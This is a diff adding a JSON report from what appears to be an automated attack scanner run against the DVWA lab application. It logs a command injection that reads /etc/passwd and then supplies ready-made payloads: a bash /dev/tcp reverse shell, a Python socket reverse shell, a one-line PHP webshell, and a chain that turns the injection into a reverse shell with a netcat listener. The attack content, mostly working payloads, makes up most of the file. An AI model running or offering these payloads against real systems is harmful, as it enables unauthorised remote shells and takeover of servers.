@@ -1,0 +1,26 @@
+{
+    "ssl_analysis": {
+        "error": "[Errno 11001] getaddrinfo failed"
+    },
+    "crawled_links": [],
+    "crawled_forms": [],
+    "xxe_scan": [],
+    "cmd_inj_scan": [
+        {
+            "type": "Command Injection (Simulated)",
+            "url": "http://dvwa.lab/vulnerabilities/exec/#",
+            "payload": "; cat /etc/passwd",
+            "indicator": "root:x:0:0:root:/root:/bin/bash"
+        }
+    ],
+    "generated_shells": "Bash: bash -i >& /dev/tcp/127.0.0.1/4444 0>&1\\nPython: python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"127.0.0.1\",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/sh\",\"-i\"]);'\\nPHP Webshell: <?php system($_GET['cmd']); ?>",
+    "rce_chains": [
+        {
+            "type": "RCE Chain (Cmd Injection)",
+            "url": "http://dvwa.lab/vulnerabilities/exec/#",
+            "chain_payload": "Original: ; cat /etc/passwd -> Chain: ; bash -i >& /dev/tcp/127.0.0.1/4444 0>&1",
+            "description": "Inject reverse shell via found command injection point. Run 'nc -lvnp 4444' first.",
+            "access_cmd": "nc -lvnp 4444"
+        }
+    ]
+}
